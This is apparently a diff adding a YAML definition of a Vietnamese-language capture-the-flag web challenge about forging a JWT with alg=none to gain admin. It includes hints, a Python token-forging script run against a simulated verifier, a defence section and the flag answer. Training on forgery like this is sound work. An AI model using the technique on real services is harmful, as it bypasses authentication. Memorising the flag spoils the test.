@@ -1,0 +1,21 @@
+title: 'CTF-02 Web: Zero-Day Cookie (JWT alg confusion)'
+description: JWT dùng thuật toán 'none' và nhầm lẫn HS256/RS256 cho phép giả mạo phiên admin.
+difficulty: medium
+category: Web Security
+time_limit_minutes: 50
+order_index: 202
+objectives:
+- Giải mã cấu trúc JWT (header.payload.signature)
+- Khai thác alg=none để bỏ qua chữ ký
+- Giả mạo role=admin để lấy flag
+hints:
+- JWT gồm 3 phần Base64URL ngăn bởi dấu chấm.
+- Đặt header alg='none' và để chữ ký rỗng.
+- Server lỗi sẽ tin token không chữ ký.
+instructions: "# CTF-02 — Zero-Day Cookie\n\n## Lý thuyết\nJWT = `base64url(header).base64url(payload).signature`. Lỗ hổng kinh điển:\nserver chấp nhận `alg: none` (không xác minh chữ ký), hoặc nhầm lẫn HS/RS.\nKẻ tấn công sửa payload (`role: admin`) và bỏ chữ ký.\n\n## Bước 1: Server giả lập (token người dùng thường)\n```bash\npython3 - <<'PY'\nimport json, base64\ndef b64(d): return base64.urlsafe_b64encode(d).rstrip(b\"=\").decode()\nhdr = {\"alg\":\"HS256\",\"typ\":\"JWT\"}\npl  = {\"user\":\"sv001\",\"role\":\"user\"}\ntok = b64(json.dumps(hdr).encode())+\".\"+b64(json.dumps(pl).encode())+\".c2ln\"\nopen(\"/tmp/jwt.txt\",\"w\").write(tok); print(\"Token:\", tok)\nPY\n```\n\n## Bước 2: Forge alg=none + role=admin\n```bash\npython3 - <<'PY'\nimport json, base64\ndef b64(d): return base64.urlsafe_b64encode(d).rstrip(b\"=\").decode()\nhdr = {\"alg\":\"none\",\"typ\":\"JWT\"}\npl  = {\"user\":\"sv001\",\"role\":\"admin\"}\nforged = b64(json.dumps(hdr).encode())+\".\"+b64(json.dumps(pl).encode())+\".\"\n# server \"yếu\" xác thực:\nparts = forged.split(\".\")\nh = json.loads(base64.urlsafe_b64decode(parts[0]+\"==\"))\np = json.loads(base64.urlsafe_b64decode(parts[1]+\"==\"))\nif h[\"alg\"]==\"none\" and p[\"role\"]==\"admin\":\n    print(\"FLAG{jwt_alg_none_admin_forgery}\")\nPY\n```\n\n## Phòng thủ\nCấm `alg=none`; cố định danh sách thuật toán cho phép; tách khóa HS/RS; dùng\n`jwt.decode(..., algorithms=[\"RS256\"])` và xác minh `iss/aud/exp`.\n"
+flags:
+- description: Giả mạo JWT alg=none thành admin
+  value: FLAG{jwt_alg_none_admin_forgery}
+  points: 100
+is_active: true
+max_score: 100
